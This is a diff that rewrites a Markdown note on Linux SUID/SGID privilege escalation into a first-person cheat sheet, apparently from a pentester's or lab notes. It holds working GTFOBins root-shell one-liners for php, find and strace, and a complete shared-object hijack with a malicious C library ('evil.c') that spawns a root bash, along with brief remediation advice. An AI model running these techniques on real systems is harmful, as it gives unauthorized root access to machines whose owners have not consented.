@@ -1,39 +1,52 @@
-# Privilege Escalation — SUID / SGID Binary Abuse
+# SUID / SGID Abuse
 
-Observed on ~4 hosts. A binary with the SUID bit set runs as its owner (often root); if the
-binary can execute commands, read/write arbitrary files, or load attacker-controlled code,
-that privilege is borrowed.
+A SUID binary runs as its owner (usually root). If it can exec, read/write files, or load
+my code, I borrow that privilege. ~4 boxes.
 
-## Patterns exploited
+```bash
+find / -type f -perm -u=s 2>/dev/null      # SUID
+find / -type f -perm -g=s 2>/dev/null      # SGID
+```
 
-- **GTFOBins SUID escapes.** Standard binaries left SUID-root:
-  - `find` → `find . -exec /bin/sh -p \; -quit`
-  - `strace` → spawn a shell under trace
-  - a language interpreter (`php`) with SUID → `-r` one-liner to run `id`/shell as root
-- **Custom SUID binary → shared-object hijack.** A bespoke root-owned SUID binary loaded a
-  shared library from a user-writable path and called a named init symbol. Running
-  `strings` on it early exposed the external `.so` path and the entry-point symbol; a
-  minimal malicious shared object at that path, exporting that symbol, executed as root.
+## Known binaries → GTFOBins
 
-## Lessons learned
+The ones I hit, all on [GTFOBins](https://gtfobins.github.io/) under *SUID*:
 
-- Always enumerate SUID/SGID early: `find / -perm -4000 -type f 2>/dev/null`.
-- For **unknown/custom** binaries, run `strings` immediately — custom library paths and
-  symbol names are the fast path, and avoid wasting time guessing standard vectors.
-- Use the `-p` flag where relevant to preserve privileges in the spawned shell.
+```bash
+php -r 'pcntl_exec("/bin/sh", ["-p"]);'    # SUID php
+./find . -exec /bin/sh -p \; -quit          # SUID find
+strace -o /dev/null /bin/sh -p              # SUID strace
+```
 
-## Root cause
+`-p` matters — it preserves the effective UID in the spawned shell.
 
-Unnecessary SUID/SGID bits on capable binaries, or SUID programs that trust
-attacker-controllable inputs (writable library search paths, relative paths).
+## Custom SUID binary → shared-object hijack
 
-## Defensive remediation
+When the SUID binary is bespoke, `strings` it *first*. On one box that exposed a library
+path it loads and the symbol it calls — so I planted my own `.so` there:
 
-- **Remove SUID/SGID** from anything that doesn't strictly need it; audit regularly
-  (`find / -perm -4000`).
-- For binaries that must be privileged, **prefer Linux capabilities** scoped to the exact
-  need over a blanket SUID bit.
-- **Pin library paths** (full paths, `RUNPATH` hardening) so SUID binaries can't load from
-  user-writable directories; never place writable dirs on the library search path.
-- Build privileged helpers minimally, with no shell-exec or arbitrary file access.
-- Monitor for new SUID files appearing on hosts (file-integrity monitoring).
+```bash
+strings /path/to/custom_suid           # reveals e.g. /home/x/.lib/libsecurity.so + init_plugin
+```
+
+```c
+/* evil.c — export the symbol the binary calls */
+#include <stdlib.h>
+void init_plugin() { setuid(0); system("/bin/bash -p"); }
+```
+
+```bash
+gcc -shared -fPIC -o /home/x/.lib/libsecurity.so evil.c
+/path/to/custom_suid                    # loads my .so as root
+```
+
+## Root cause & fix
+
+Unnecessary SUID bit on a capable binary, or a SUID program trusting a user-writable
+library path.
+
+**Fix (blue team):** strip SUID from anything that doesn't need it (`find / -perm -4000`);
+prefer scoped capabilities; pin library paths so SUID binaries can't load from writable
+dirs; file-integrity monitoring on new SUID files.
+
+*— boaz*
